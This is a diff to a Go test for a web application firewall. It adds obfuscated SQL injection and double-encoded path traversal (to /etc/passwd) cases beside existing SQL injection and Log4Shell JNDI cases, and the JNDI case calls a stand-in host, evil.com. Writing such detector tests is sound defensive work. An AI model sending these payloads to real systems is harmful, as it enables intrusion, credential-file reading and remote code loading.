@@ -10,6 +10,12 @@ func TestWafAndSshBastionGuard(t *testing.T) {
 	if hit := inspectWAF("/svc/portal?q=1' UNION SELECT * FROM users--", "Mozilla/5.0"); hit == nil || hit.Category != "SQL_INJECTION" {
 		t.Fatalf("expected SQL_INJECTION block, got %+v", hit)
 	}
+	if hit := inspectWAF("/svc/portal?q=1' UN/**/ION SE/**/LECT * FROM users--", "Mozilla/5.0"); hit == nil || hit.Category != "SQL_INJECTION" {
+		t.Fatalf("expected obfuscated SQL_INJECTION block, got %+v", hit)
+	}
+	if hit := inspectWAF("/svc/portal?f=%252e%252e%252fetc/passwd", "Mozilla/5.0"); hit == nil || hit.Category != "PATH_TRAVERSAL" {
+		t.Fatalf("expected double-encoded PATH_TRAVERSAL block, got %+v", hit)
+	}
 	if hit := inspectWAF("/svc/portal?x=${jndi:ldap://evil.com/a}", "Mozilla/5.0"); hit == nil || hit.Category != "LOG4SHELL_JNDI" {
 		t.Fatalf("expected LOG4SHELL_JNDI block, got %+v", hit)
 	}
